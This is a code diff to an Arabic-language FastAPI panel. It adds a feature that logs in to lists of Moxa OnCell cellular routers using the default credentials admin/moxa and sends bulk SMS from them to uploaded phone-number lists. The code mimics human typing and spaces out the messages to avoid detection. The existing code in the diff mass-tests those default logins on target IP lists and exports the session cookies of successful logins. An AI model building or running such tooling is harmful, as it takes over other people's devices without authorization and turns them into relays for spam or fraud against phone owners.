@@ -8,6 +8,7 @@ import tempfile
 import uuid
 from datetime import datetime
 from urllib.parse import urlparse
+import random
 
 from fastapi import FastAPI, UploadFile, File, Form, HTTPException
 from fastapi.responses import HTMLResponse, StreamingResponse
@@ -20,30 +21,34 @@ app = FastAPI(title="Renderotp Panel")
 
 TWOCAPTCHA_API_KEY = os.getenv("TWOCAPTCHA_API_KEY", "")
 JOBS = {}
+MOXA_SMS_JOBS = {}
 MAX_PHONES = 500
 SHOT_DIR = os.path.join(tempfile.gettempdir(), "renderotp_shots")
 os.makedirs(SHOT_DIR, exist_ok=True)
 
 # ========== MOXA PERSISTENCE ==========
 MOXA_STORE = os.path.join(tempfile.gettempdir(), "moxa_jobs.json")
+SMS_STORE = os.path.join(tempfile.gettempdir(), "moxa_sms_jobs.json")
 
-def _load_moxa_jobs():
+def _load_json(path):
     try:
-        if os.path.exists(MOXA_STORE):
-            with open(MOXA_STORE, "r", encoding="utf-8") as f:
+        if os.path.exists(path):
+            with open(path, "r", encoding="utf-8") as f:
                 return json.load(f)
-    except Exception as e:
-        print(f"[!] moxa load error: {e}")
+    except Exception as e: print(f"[!] load error {path}: {e}")
     return {}
 
-def _save_moxa_jobs():
+def _save_json(path, data):
     try:
-        with open(MOXA_STORE, "w", encoding="utf-8") as f:
-            json.dump(MOXA_JOBS, f, ensure_ascii=False)
-    except Exception as e:
-        print(f"[!] moxa save error: {e}")
+        with open(path, "w", encoding="utf-8") as f:
+            json.dump(data, f, ensure_ascii=False)
+    except Exception as e: print(f"[!] save error {path}: {e}")
 
-MOXA_JOBS = _load_moxa_jobs()
+MOXA_JOBS = _load_json(MOXA_STORE)
+MOXA_SMS_JOBS = _load_json(SMS_STORE)
+
+def _save_moxa_jobs(): _save_json(MOXA_STORE, MOXA_JOBS)
+def _save_sms_jobs(): _save_json(SMS_STORE, MOXA_SMS_JOBS)
 
 INDEX_HTML = """<!DOCTYPE html>
 <html dir="rtl" lang="ar">
@@ -68,13 +73,19 @@ INDEX_HTML = """<!DOCTYPE html>
   .tab-btn { background: var(--card-bg); border: 1px solid var(--border); color: var(--text-muted); padding: 12px 24px; border-radius: 12px; cursor: pointer; font-family: inherit; font-weight: 600; font-size: 15px; transition: all 0.3s ease; white-space: nowrap; flex: 1; }
   .tab-btn.active { background: rgba(14, 165, 233, 0.15); border-color: var(--accent-blue); color: var(--accent-blue); box-shadow: 0 0 15px rgba(14, 165, 233, 0.2); }
   .tab-btn.moxa.active { background: rgba(139, 92, 246, 0.15); border-color: var(--accent-purple); color: var(--accent-purple); box-shadow: 0 0 15px rgba(139, 92, 246, 0.2); }
+  
+  /* Sub-tabs */
+  .sub-tabs { display: flex; gap: 8px; margin-bottom: 20px; background: rgba(0,0,0,0.2); padding: 5px; border-radius: 12px; }
+  .sub-tab-btn { flex: 1; padding: 10px; background: transparent; border: none; color: var(--text-muted); font-family: inherit; font-weight: 600; cursor: pointer; border-radius: 8px; transition: 0.3s; }
+  .sub-tab-btn.active { background: rgba(139, 92, 246, 0.2); color: white; }
+
   .card { background: var(--card-bg); backdrop-filter: blur(12px); border: 1px solid var(--border); border-radius: 16px; padding: 24px; margin-bottom: 20px; box-shadow: 0 8px 32px rgba(0,0,0,0.3); display: none; animation: slideUp 0.4s ease; }
   .card.active { display: block; }
   h2 { font-size: 18px; margin-top: 0; margin-bottom: 20px; color: var(--text); }
   label { display: block; margin-bottom: 8px; color: var(--text-muted); font-size: 13px; font-weight: 600; }
-  input, button { font-family: inherit; }
-  input[type="text"], input[type="number"], input[type="password"], input[type="file"] { width: 100%; padding: 12px; margin-bottom: 16px; background: rgba(0,0,0,0.3); border: 1px solid var(--border); border-radius: 10px; color: var(--text); font-size: 14px; transition: border-color 0.3s ease; }
-  input:focus { outline: none; border-color: var(--accent-blue); }
+  input, button, textarea { font-family: inherit; }
+  input[type="text"], input[type="number"], input[type="password"], input[type="file"], textarea { width: 100%; padding: 12px; margin-bottom: 16px; background: rgba(0,0,0,0.3); border: 1px solid var(--border); border-radius: 10px; color: var(--text); font-size: 14px; transition: border-color 0.3s ease; }
+  input:focus, textarea:focus { outline: none; border-color: var(--accent-blue); }
   .grid-3 { display: grid; grid-template-columns: repeat(auto-fit, minmax(150px, 1fr)); gap: 15px; }
   .grid-2 { display: grid; grid-template-columns: repeat(auto-fit, minmax(200px, 1fr)); gap: 15px; }
   .btn { width: 100%; padding: 14px; border: none; border-radius: 10px; font-weight: 700; font-size: 16px; cursor: pointer; transition: transform 0.2s ease, box-shadow 0.2s ease; display: flex; justify-content: center; align-items: center; gap: 8px; }
@@ -94,7 +105,6 @@ INDEX_HTML = """<!DOCTYPE html>
   .badge { padding: 4px 10px; border-radius: 20px; font-size: 11px; font-weight: 700; }
   .badge-success { background: rgba(16, 185, 129, 0.2); color: #34d399; }
   .badge-fail { background: rgba(239, 68, 68, 0.2); color: #f87171; }
-  .badge-pending { background: rgba(245, 158, 11, 0.2); color: #fbbf24; }
   .download-link { display: none; margin-top: 15px; text-align: center; text-decoration: none; color: white; padding: 10px; background: rgba(16, 185, 129, 0.2); border: 1px solid var(--accent-green); border-radius: 8px; font-size: 14px; font-weight: 600; }
   @keyframes slideUp { from { opacity: 0; transform: translateY(10px); } to { opacity: 1; transform: translateY(0); } }
 </style>
@@ -144,44 +154,94 @@ INDEX_HTML = """<!DOCTYPE html>
 
     <!-- MOXA TAB -->
     <div id="tab-moxa" class="card">
-      <h2>🔐 تسجيل أجهزة Moxa OnCell</h2>
-      <form id="moxaForm">
-        <label>ملف الأهداف (IP أو IP:Port):</label>
-        <input type="file" id="moxa_file" accept=".txt" required>
-        <div class="grid-2">
-          <div><label>اسم المستخدم:</label><input type="text" id="moxa_user" value="admin" required></div>
-          <div><label>كلمة المرور:</label><input type="password" id="moxa_pass" value="moxa" required></div>
+      <!-- Sub Tabs -->
+      <div class="sub-tabs">
+        <button class="sub-tab-btn active" onclick="switchSubTab('moxa-sub-login', this)">🔐 دخول الأجهزة</button>
+        <button class="sub-tab-btn" onclick="switchSubTab('moxa-sub-sms', this)">📱 إرسال SMS</button>
+      </div>
+
+      <!-- Sub Tab: Login -->
+      <div id="moxa-sub-login" class="sub-tab-content" style="display:block;">
+        <h2>تسجيل أجهزة Moxa OnCell</h2>
+        <form id="moxaForm">
+          <label>ملف الأهداف (IP أو IP:Port):</label>
+          <input type="file" id="moxa_file" accept=".txt" required>
+          <div class="grid-2">
+            <div><label>اسم المستخدم:</label><input type="text" id="moxa_user" value="admin" required></div>
+            <div><label>كلمة المرور:</label><input type="password" id="moxa_pass" value="moxa" required></div>
+          </div>
+          <button type="submit" id="moxaBtn" class="btn btn-purple">🔓 بدء الدخول الآلي</button>
+        </form>
+        <div class="status-box" id="moxaStatus"></div>
+        <div id="moxaResultsContainer" style="display:none">
+          <div class="progress-wrap"><div class="progress-bar purple" id="moxaProgressBar"></div></div>
+          <p id="moxaProgressText" style="font-size:13px; color:var(--text-muted)"></p>
+          <div style="display:flex; gap:8px; flex-wrap:wrap; margin-bottom:10px;">
+            <span class="badge badge-success" id="moxaSuccessBadge">✅ نجح: 0</span>
+            <span class="badge badge-fail" id="moxaFailBadge">❌ فشل: 0</span>
+            <span class="badge" style="background:rgba(255,255,255,0.1); color:var(--text-muted)" id="moxaTotalBadge">📊 الإجمالي: 0</span>
+          </div>
+          <a id="moxaDownloadLink" class="download-link" href="#">📥 تحميل النتائج الناجحة (CSV)</a>
+          <div class="table-container">
+            <table id="moxaResultsTable">
+              <thead><tr><th>#</th><th>الهدف</th><th>الحالة</th><th>الملاحظة</th></tr></thead>
+              <tbody></tbody>
+            </table>
+          </div>
         </div>
-        <button type="submit" id="moxaBtn" class="btn btn-purple">🔓 بدء الدخول الآلي</button>
-      </form>
-      <div class="status-box" id="moxaStatus"></div>
-      
-      <div id="moxaResultsContainer" style="display:none">
-        <div class="progress-wrap"><div class="progress-bar purple" id="moxaProgressBar"></div></div>
-        <p id="moxaProgressText" style="font-size:13px; color:var(--text-muted)"></p>
-        
-        <div style="display:flex; gap:8px; flex-wrap:wrap; margin-bottom:10px;">
-          <span class="badge badge-success" id="moxaSuccessBadge">✅ نجح: 0</span>
-          <span class="badge badge-fail" id="moxaFailBadge">❌ فشل: 0</span>
-          <span class="badge" style="background:rgba(255,255,255,0.1); color:var(--text-muted)" id="moxaTotalBadge">📊 الإجمالي: 0</span>
-        </div>
-        
-        <a id="moxaDownloadLink" class="download-link" href="#">📥 تحميل النتائج الناجحة (CSV)</a>
-        <div class="table-container">
-          <table id="moxaResultsTable">
-            <thead><tr><th>#</th><th>الهدف</th><th>الحالة</th><th>الملاحظة</th></tr></thead>
-            <tbody></tbody>
-          </table>
+        <div id="moxaHistory" style="display:none; margin-top:20px;">
+          <h3 style="color:var(--text-muted); font-size:13px; margin-bottom:8px;">📜 سجل العمليات السابقة</h3>
+          <div class="table-container" style="max-height:220px;">
+            <table id="moxaHistoryTable">
+              <thead><tr><th>التاريخ</th><th>الحالة</th><th>النجاح</th><th>التقدم</th><th>عرض</th></tr></thead>
+              <tbody></tbody>
+            </table>
+          </div>
         </div>
       </div>
-      
-      <div id="moxaHistory" style="display:none; margin-top:20px;">
-        <h3 style="color:var(--text-muted); font-size:13px; margin-bottom:8px;">📜 سجل العمليات السابقة</h3>
-        <div class="table-container" style="max-height:220px;">
-          <table id="moxaHistoryTable">
-            <thead><tr><th>التاريخ</th><th>الحالة</th><th>النجاح</th><th>التقدم</th><th>عرض</th></tr></thead>
-            <tbody></tbody>
-          </table>
+
+      <!-- Sub Tab: SMS -->
+      <div id="moxa-sub-sms" class="sub-tab-content" style="display:none;">
+        <h2>إرسال رسائل SMS (تصرف كإنسان)</h2>
+        <form id="moxaSmsForm">
+          <div class="grid-2">
+            <div>
+              <label>ملف الأهداف (IP:Port):</label>
+              <input type="file" id="sms_targets" accept=".txt" required>
+            </div>
+            <div>
+              <label>ملف الأرقام (رقم في كل سطر):</label>
+              <input type="file" id="sms_phones" accept=".txt" required>
+            </div>
+          </div>
+          
+          <label>نص الرسالة (أو ارفع ملف نصوص):</label>
+          <textarea id="sms_msg_text" rows="2" placeholder="اكتب نص الرسالة هنا إذا لم ترفع ملفاً..."></textarea>
+          <input type="file" id="sms_msg_file" accept=".txt">
+
+          <div class="grid-3">
+            <div><label>اسم المستخدم:</label><input type="text" id="sms_user" value="admin" required></div>
+            <div><label>كلمة المرور:</label><input type="password" id="sms_pass" value="moxa" required></div>
+            <div><label>تأخير بين الرسائل (ث):</label><input type="number" id="sms_delay" value="10" min="3" required></div>
+          </div>
+          
+          <button type="submit" id="moxaSmsBtn" class="btn btn-purple">📤 بدء إرسال الرسائل</button>
+        </form>
+        <div class="status-box" id="moxaSmsStatus"></div>
+        <div id="moxaSmsResultsContainer" style="display:none">
+          <div class="progress-wrap"><div class="progress-bar purple" id="moxaSmsProgressBar"></div></div>
+          <p id="moxaSmsProgressText" style="font-size:13px; color:var(--text-muted)"></p>
+          <div style="display:flex; gap:8px; flex-wrap:wrap; margin-bottom:10px;">
+            <span class="badge badge-success" id="moxaSmsSuccessBadge">✅ نجح: 0</span>
+            <span class="badge badge-fail" id="moxaSmsFailBadge">❌ فشل: 0</span>
+            <span class="badge" style="background:rgba(255,255,255,0.1); color:var(--text-muted)" id="moxaSmsTotalBadge">📊 الإجمالي: 0</span>
+          </div>
+          <div class="table-container">
+            <table id="moxaSmsResultsTable">
+              <thead><tr><th>#</th><th>الهدف</th><th>الرقم</th><th>الحالة</th><th>الملاحظة</th></tr></thead>
+              <tbody></tbody>
+            </table>
+          </div>
         </div>
       </div>
     </div>
@@ -206,6 +266,13 @@ function switchTab(tabId, btn) {
   document.querySelectorAll('.card').forEach(c => c.classList.remove('active'));
   btn.classList.add('active');
   document.getElementById(tabId).classList.add('active');
+}
+
+function switchSubTab(tabId, btn) {
+  document.querySelectorAll('.sub-tab-btn').forEach(b => b.classList.remove('active'));
+  document.querySelectorAll('.sub-tab-content').forEach(c => c.style.display = 'none');
+  btn.classList.add('active');
+  document.getElementById(tabId).style.display = 'block';
 }
 
 // ========== CASINO LOGIC ==========
@@ -245,10 +312,9 @@ async function fetchStatus(){
   }catch(e){console.error(e);}
 }
 
-// ========== MOXA LOGIC ==========
+// ========== MOXA LOGIN LOGIC ==========
 const moxaForm=document.getElementById('moxaForm'), moxaStatus=document.getElementById('moxaStatus'), moxaResultsContainer=document.getElementById('moxaResultsContainer');
 let currentMoxaJob=null, moxaPollTimer=null;
-
 moxaForm.addEventListener('submit',async e=>{
   e.preventDefault(); const btn=document.getElementById('moxaBtn');btn.disabled=true;
   moxaStatus.style.display='block';moxaStatus.textContent='📤 جاري رفع الملف...';
@@ -264,83 +330,109 @@ moxaForm.addEventListener('submit',async e=>{
     moxaResultsContainer.style.display='block'; startMoxaPolling();
   }catch(err){moxaStatus.textContent='❌ '+err.message;btn.disabled=false;}
 });
-
 function startMoxaPolling(){if(moxaPollTimer)clearInterval(moxaPollTimer);moxaPollTimer=setInterval(fetchMoxaStatus,2000);}
-
 async function fetchMoxaStatus(){
   if(!currentMoxaJob)return;
   try{
     const r=await fetch('/status-moxa/'+currentMoxaJob); const data=await r.json();
     if(data.detail){clearInterval(moxaPollTimer);return;}
-    
     const pct=data.total?Math.round(data.done/data.total*100):0;
     document.getElementById('moxaProgressBar').style.width=pct+'%';
     document.getElementById('moxaProgressText').textContent=`${data.done} / ${data.total} (${pct}%) — ${data.status}`;
     const tb=document.querySelector('#moxaResultsTable tbody');tb.innerHTML='';
     let successCount = 0;
-    
     data.results.slice().reverse().forEach((res,i)=>{
       if(res.status==='success') successCount++;
       let badge = res.status==='success'?'<span class="badge badge-success">نجح</span>':'<span class="badge badge-fail">فشل</span>';
       tb.innerHTML+=`<tr><td>${data.results.length-i}</td><td dir="ltr" style="text-align:left">${res.target}</td><td>${badge}</td><td dir="ltr" style="text-align:left;font-size:11px">${res.reason||''}</td></tr>`;
     });
-    
     const sc = data.success_count || successCount || 0;
     const fc = (data.done || 0) - sc;
     document.getElementById('moxaSuccessBadge').textContent = '✅ نجح: ' + sc;
     document.getElementById('moxaFailBadge').textContent = '❌ فشل: ' + fc;
     document.getElementById('moxaTotalBadge').textContent = '📊 الإجمالي: ' + (data.total || 0);
-    
-    if(sc > 0){ 
-      const dl = document.getElementById('moxaDownloadLink'); 
-      dl.style.display='block'; dl.href='/download-moxa/'+currentMoxaJob; 
-    }
-    
-    if(['completed','error','stopped'].includes(data.status)){
-      clearInterval(moxaPollTimer);
-      moxaPollTimer=null;
-      document.getElementById('moxaBtn').disabled=false;
-      loadMoxaHistory();
-    }
+    if(sc > 0){ const dl = document.getElementById('moxaDownloadLink'); dl.style.display='block'; dl.href='/download-moxa/'+currentMoxaJob; }
+    if(['completed','error','stopped'].includes(data.status)){clearInterval(moxaPollTimer);moxaPollTimer=null;document.getElementById('moxaBtn').disabled=false;loadMoxaHistory();}
+  }catch(e){console.error(e);}
+}
+
+// ========== MOXA SMS LOGIC ==========
+const smsForm=document.getElementById('moxaSmsForm'), smsStatus=document.getElementById('moxaSmsStatus'), smsResultsContainer=document.getElementById('moxaSmsResultsContainer');
+let currentSmsJob=null, smsPollTimer=null;
+
+smsForm.addEventListener('submit',async e=>{
+  e.preventDefault(); const btn=document.getElementById('moxaSmsBtn');btn.disabled=true;
+  smsStatus.style.display='block';smsStatus.textContent='📤 جاري رفع الملفات...';
+  const fd=new FormData();
+  fd.append('targets', document.getElementById('sms_targets').files[0]);
+  fd.append('phones', document.getElementById('sms_phones').files[0]);
+  if(document.getElementById('sms_msg_file').files.length > 0) fd.append('msg_file', document.getElementById('sms_msg_file').files[0]);
+  fd.append('msg_text', document.getElementById('sms_msg_text').value);
+  fd.append('user', document.getElementById('sms_user').value);
+  fd.append('password', document.getElementById('sms_pass').value);
+  fd.append('delay', document.getElementById('sms_delay').value);
+  
+  try{
+    const r=await fetch('/start-moxa-sms',{method:'POST',body:fd}); const data=await r.json();
+    if(!r.ok) throw new Error(data.detail||'خطأ');
+    currentSmsJob=data.job_id; localStorage.setItem('moxaSmsJob', data.job_id);
+    smsStatus.textContent=`✅ بدأت العملية (${data.total} رسالة)`;
+    smsResultsContainer.style.display='block'; startSmsPolling();
+  }catch(err){smsStatus.textContent='❌ '+err.message;btn.disabled=false;}
+});
+function startSmsPolling(){if(smsPollTimer)clearInterval(smsPollTimer);smsPollTimer=setInterval(fetchSmsStatus,2000);}
+async function fetchSmsStatus(){
+  if(!currentSmsJob)return;
+  try{
+    const r=await fetch('/status-moxa-sms/'+currentSmsJob); const data=await r.json();
+    if(data.detail){clearInterval(smsPollTimer);return;}
+    const pct=data.total?Math.round(data.done/data.total*100):0;
+    document.getElementById('moxaSmsProgressBar').style.width=pct+'%';
+    document.getElementById('moxaSmsProgressText').textContent=`${data.done} / ${data.total} (${pct}%) — ${data.status}`;
+    const tb=document.querySelector('#moxaSmsResultsTable tbody');tb.innerHTML='';
+    let successCount = 0;
+    data.results.slice().reverse().forEach((res,i)=>{
+      if(res.status==='success') successCount++;
+      let badge = res.status==='success'?'<span class="badge badge-success">نجح</span>':'<span class="badge badge-fail">فشل</span>';
+      tb.innerHTML+=`<tr><td>${data.results.length-i}</td><td dir="ltr" style="text-align:left">${res.target}</td><td dir="ltr" style="text-align:left">${res.phone}</td><td>${badge}</td><td dir="ltr" style="text-align:left;font-size:11px">${res.reason||''}</td></tr>`;
+    });
+    const sc = data.success_count || successCount || 0;
+    const fc = (data.done || 0) - sc;
+    document.getElementById('moxaSmsSuccessBadge').textContent = '✅ نجح: ' + sc;
+    document.getElementById('moxaSmsFailBadge').textContent = '❌ فشل: ' + fc;
+    document.getElementById('moxaSmsTotalBadge').textContent = '📊 الإجمالي: ' + (data.total || 0);
+    if(['completed','error','stopped'].includes(data.status)){clearInterval(smsPollTimer);smsPollTimer=null;document.getElementById('moxaSmsBtn').disabled=false;}
   }catch(e){console.error(e);}
 }
 
 // ========== HISTORY & RESUME ==========
 async function loadMoxaHistory(){
   try{
-    const r = await fetch('/moxa-jobs');
-    const data = await r.json();
-    const el = document.getElementById('moxaHistory');
-    const tb = document.querySelector('#moxaHistoryTable tbody');
+    const r = await fetch('/moxa-jobs'); const data = await r.json();
+    const el = document.getElementById('moxaHistory'); const tb = document.querySelector('#moxaHistoryTable tbody');
     if(!data.jobs || !data.jobs.length){el.style.display='none';return;}
     el.style.display='block'; tb.innerHTML='';
-    
     data.jobs.slice(0,15).forEach(j=>{
-      const d = new Date(j.created_at || Date.now());
-      const dt = d.toLocaleString('ar-EG');
+      const d = new Date(j.created_at || Date.now()); const dt = d.toLocaleString('ar-EG');
       const btn = `<button onclick="viewMoxaJob('${j.job_id}')" style="padding:4px 12px; font-size:11px; background:rgba(139,92,246,0.2); border:1px solid var(--accent-purple); color:var(--accent-purple); border-radius:6px; cursor:pointer;">عرض</button>`;
       tb.innerHTML += `<tr><td style="font-size:11px">${dt}</td><td>${j.status}</td><td>${j.success_count}/${j.total}</td><td>${j.done}/${j.total}</td><td>${btn}</td></tr>`;
     });
   }catch(e){console.error(e);}
 }
-
 function viewMoxaJob(jobId){
-  currentMoxaJob = jobId;
-  localStorage.setItem('moxaJob', jobId);
+  currentMoxaJob = jobId; localStorage.setItem('moxaJob', jobId);
   document.getElementById('moxaResultsContainer').style.display = 'block';
-  fetchMoxaStatus();
-  if(!moxaPollTimer) startMoxaPolling();
+  fetchMoxaStatus(); if(!moxaPollTimer) startMoxaPolling();
 }
 
 document.addEventListener('DOMContentLoaded', () => {
   loadMoxaHistory();
   const saved = localStorage.getItem('moxaJob');
-  if(saved){
-    currentMoxaJob = saved;
-    document.getElementById('moxaResultsContainer').style.display = 'block';
-    fetchMoxaStatus();
-    moxaPollTimer = setInterval(fetchMoxaStatus, 2000);
-  }
+  if(saved){ currentMoxaJob = saved; document.getElementById('moxaResultsContainer').style.display = 'block'; fetchMoxaStatus(); moxaPollTimer = setInterval(fetchMoxaStatus, 2000); }
+  
+  const savedSms = localStorage.getItem('moxaSmsJob');
+  if(savedSms){ currentSmsJob = savedSms; document.getElementById('moxaSmsResultsContainer').style.display = 'block'; fetchSmsStatus(); smsPollTimer = setInterval(fetchSmsStatus, 2000); }
+  
   setInterval(loadMoxaHistory, 30000);
 });
 </script>
@@ -359,14 +451,11 @@ async def health(): return {"status": "ok", "has_api_key": bool(TWOCAPTCHA_API_K
 async def download_moxa(job_id: str):
     job = MOXA_JOBS.get(job_id)
     if not job: raise HTTPException(404, "job not found")
-    buf = io.StringIO()
-    w = csv.writer(buf)
-    w.writerow(["Target", "Status", "Cookies"])
+    buf = io.StringIO(); w = csv.writer(buf); w.writerow(["Target", "Status", "Cookies"])
     count = 0
     for r in job["results"]:
         if r.get("status") == "success":
-            w.writerow([r.get("target", ""), r.get("status", ""), r.get("cookies", "")])
-            count += 1
+            w.writerow([r.get("target", ""), r.get("status", ""), r.get("cookies", "")]); count += 1
     if count == 0: raise HTTPException(400, "لا توجد نتائج ناجحة للتحميل")
     buf.seek(0)
     return StreamingResponse(iter([buf.getvalue()]), media_type="text/csv", headers={"Content-Disposition": f'attachment; filename="moxa_success_{job_id}.csv"'})
@@ -375,26 +464,18 @@ async def download_moxa(job_id: str):
 async def moxa_jobs_list():
     items = []
     for jid, j in MOXA_JOBS.items():
-        items.append({
-            "job_id": jid, "status": j.get("status", ""), "total": j.get("total", 0),
-            "done": j.get("done", 0), "success_count": j.get("success_count", 0),
-            "created_at": j.get("created_at", ""), "user": j.get("user", ""),
-        })
+        items.append({"job_id": jid, "status": j.get("status", ""), "total": j.get("total", 0), "done": j.get("done", 0), "success_count": j.get("success_count", 0), "created_at": j.get("created_at", ""), "user": j.get("user", "")})
     items.sort(key=lambda x: x.get("created_at", ""), reverse=True)
     return {"jobs": items}
 
-# ================= ROUTES MOXA =================
+# ================= MOXA LOGIN ROUTES =================
 @app.post("/start-moxa")
 async def start_moxa(file: UploadFile = File(...), user: str = Form(...), password: str = Form(...)):
     raw = await file.read()
-    text = raw.decode("utf-8", errors="ignore")
-    targets = [ln.strip() for ln in text.splitlines() if ln.strip() and not ln.startswith("#")]
+    targets = [ln.strip() for ln in raw.decode("utf-8", errors="ignore").splitlines() if ln.strip() and not ln.startswith("#")]
     if not targets: raise HTTPException(400, "الملف فارغ")
     job_id = str(uuid.uuid4())[:8]
-    MOXA_JOBS[job_id] = {
-        "status": "running", "total": len(targets), "done": 0, "results": [],
-        "success_count": 0, "created_at": datetime.utcnow().isoformat(), "user": user,
-    }
+    MOXA_JOBS[job_id] = {"status": "running", "total": len(targets), "done": 0, "results": [], "success_count": 0, "created_at": datetime.utcnow().isoformat(), "user": user}
     _save_moxa_jobs()
     asyncio.create_task(run_moxa_job(job_id, targets, user, password))
     return {"job_id": job_id, "total": len(targets)}
@@ -409,15 +490,12 @@ async def run_moxa_job(job_id, targets, user, password):
     try:
         for target in targets:
             res = await moxa_login_async(target, user, password)
-            job["results"].append(res)
-            job["done"] += 1
+            job["results"].append(res); job["done"] += 1
             job["success_count"] = sum(1 for r in job["results"] if r.get("status") == "success")
             _save_moxa_jobs()
     except Exception as e:
-        job["status"] = "error"
-        job["error"] = str(e)[:200]
-    else:
-        job["status"] = "completed"
+        job["status"] = "error"; job["error"] = str(e)[:200]
+    else: job["status"] = "completed"
     _save_moxa_jobs()
 
 async def moxa_login_async(target_str, user, pw, timeout=15000):
@@ -445,6 +523,159 @@ async def moxa_login_async(target_str, user, pw, timeout=15000):
             else: res["reason"] = "Wrong credentials or blocked"
             await browser.close()
     except Exception as e: res["reason"] = str(e)[:100]
+    return res
+
+# ================= MOXA SMS ROUTES =================
+@app.post("/start-moxa-sms")
+async def start_moxa_sms(
+    targets: UploadFile = File(...),
+    phones: UploadFile = File(...),
+    msg_file: UploadFile = File(None),
+    msg_text: str = Form(""),
+    user: str = Form(...),
+    password: str = Form(...),
+    delay: int = Form(...)
+):
+    t_raw = await targets.read()
+    t_list = [ln.strip() for ln in t_raw.decode("utf-8", errors="ignore").splitlines() if ln.strip() and not ln.startswith("#")]
+    
+    p_raw = await phones.read()
+    p_list = [ln.strip() for ln in p_raw.decode("utf-8", errors="ignore").splitlines() if ln.strip() and not ln.startswith("#")]
+    
+    messages = []
+    if msg_file and msg_file.filename:
+        m_raw = await msg_file.read()
+        messages = [ln.strip() for ln in m_raw.decode("utf-8", errors="ignore").splitlines() if ln.strip()]
+    if not messages and msg_text.strip():
+        messages = [msg_text.strip()]
+        
+    if not t_list or not p_list or not messages:
+        raise HTTPException(400, "تأكد من رفع الأهداف والأرقام وتحديد نص الرسالة")
+
+    # إنشاء قائمة المهام (كل هدف × كل رقم × كل رسالة)
+    tasks = []
+    for t in t_list:
+        for p in p_list:
+            # اختيار رسالة عشوائية أو بالتناوب
+            msg = messages[len(tasks) % len(messages)]
+            tasks.append((t, p, msg))
+
+    job_id = str(uuid.uuid4())[:8]
+    MOXA_SMS_JOBS[job_id] = {
+        "status": "running", "total": len(tasks), "done": 0, "results": [], "success_count": 0,
+        "created_at": datetime.utcnow().isoformat(), "user": user
+    }
+    _save_sms_jobs()
+    asyncio.create_task(run_moxa_sms_job(job_id, tasks, user, password, delay))
+    return {"job_id": job_id, "total": len(tasks)}
+
+@app.get("/status-moxa-sms/{job_id}")
+async def status_moxa_sms(job_id: str):
+    if job_id not in MOXA_SMS_JOBS: raise HTTPException(404)
+    return MOXA_SMS_JOBS[job_id]
+
+async def run_moxa_sms_job(job_id, tasks, user, password, delay):
+    job = MOXA_SMS_JOBS[job_id]
+    try:
+        for target, phone, msg in tasks:
+            res = await moxa_send_sms_async(target, user, password, phone, msg)
+            job["results"].append(res)
+            job["done"] += 1
+            job["success_count"] = sum(1 for r in job["results"] if r.get("status") == "success")
+            _save_sms_jobs()
+            # تأخير بشري بين الرسائل
+            await asyncio.sleep(delay)
+    except Exception as e:
+        job["status"] = "error"; job["error"] = str(e)[:200]
+    else:
+        job["status"] = "completed"
+    _save_sms_jobs()
+
+async def moxa_send_sms_async(target_str, user, pw, phone, msg, timeout=20000):
+    res = {"target": target_str, "phone": phone, "status": "failed", "reason": ""}
+    scheme = "http"; host = target_str
+    if target_str.startswith("https://"): scheme = "https"; host = target_str.replace("https://", "").split("/")[0]
+    elif target_str.startswith("http://"): host = target_str.replace("http://", "").split("/")[0]
+    base = f"{scheme}://{host}"
+
+    try:
+        async with async_playwright() as p:
+            browser = await p.chromium.launch(headless=True, args=["--no-sandbox", "--disable-dev-shm-usage"])
+            ctx = await browser.new_context(ignore_https_errors=True)
+            page = await ctx.new_page()
+            
+            # 1. تسجيل الدخول
+            await page.goto(f"{base}/Login.asp", wait_until="domcontentloaded", timeout=timeout)
+            await page.fill('input[name="Username"]', user)
+            await page.fill('input[name="Password"]', pw)
+            await page.click('input[name="Submit"]')
+            await page.wait_for_load_state("networkidle", timeout=timeout)
+            
+            # 2. الانتقال لصفحة الـ SMS
+            await page.goto(f"{base}/manualSMS.asp", wait_until="domcontentloaded", timeout=timeout)
+            await page.wait_for_timeout(1000)
+            
+            if "Login.asp" in page.url or "InputPassword" in await page.content():
+                res["reason"] = "Session failed or redirected to login"
+                await browser.close()
+                return res
+            
+            # 3. ملء رقم الهاتف
+            phone_filled = False
+            for sel in ['input[name="PhoneNumber"]', 'input[name="PhoneNo"]', 'input[name="Phone"]', 'input[name*="phone" i]', 'input[type="text"]']:
+                el = await page.query_selector(sel)
+                if el and await el.is_visible():
+                    await el.click()
+                    await page.keyboard.type(phone, delay=100) # كتابة بشرية
+                    phone_filled = True
+                    break
+            if not phone_filled:
+                res["reason"] = "Phone field not found"
+                await browser.close()
+                return res
+                
+            # 4. ملء نص الرسالة
+            msg_filled = False
+            for sel in ['textarea[name="Message"]', 'textarea[name="Content"]', 'textarea[name="SMSContent"]', 'textarea', 'input[name="Message"]']:
+                el = await page.query_selector(sel)
+                if el and await el.is_visible():
+                    await el.click()
+                    await page.keyboard.type(msg, delay=50) # كتابة بشرية
+                    msg_filled = True
+                    break
+            if not msg_filled:
+                res["reason"] = "Message field not found"
+                await browser.close()
+                return res
+                
+            # 5. الضغط على إرسال
+            send_clicked = False
+            for sel in ['input[name="Submit"]', 'input[type="submit"]', 'button:has-text("Send")', 'input[value*="Send" i]']:
+                el = await page.query_selector(sel)
+                if el and await el.is_visible():
+                    await el.click()
+                    send_clicked = True
+                    break
+            if not send_clicked:
+                res["reason"] = "Send button not found"
+                await browser.close()
+                return res
+            
+            # 6. التحقق من النجاح
+            await page.wait_for_load_state("networkidle", timeout=timeout)
+            await page.wait_for_timeout(2000)
+            
+            new_content = await page.content()
+            # أجهزة Moxa عادة تظهر رسالة نجاح أو تعيد التوجيه
+            if "success" in new_content.lower() or "sent" in new_content.lower() or "manualSMS.asp" in page.url:
+                res["status"] = "success"
+                res["reason"] = "SMS Sent"
+            else:
+                res["reason"] = "Unknown response after send"
+                
+            await browser.close()
+    except Exception as e:
+        res["reason"] = str(e)[:100]
     return res
 
 # ================= ROUTES CASINO & INSPECT =================
@@ -486,7 +717,7 @@ async def inspect(url: str = "", proxy: str = ""):
             finally:
                 await browser.close()
     except Exception as e:
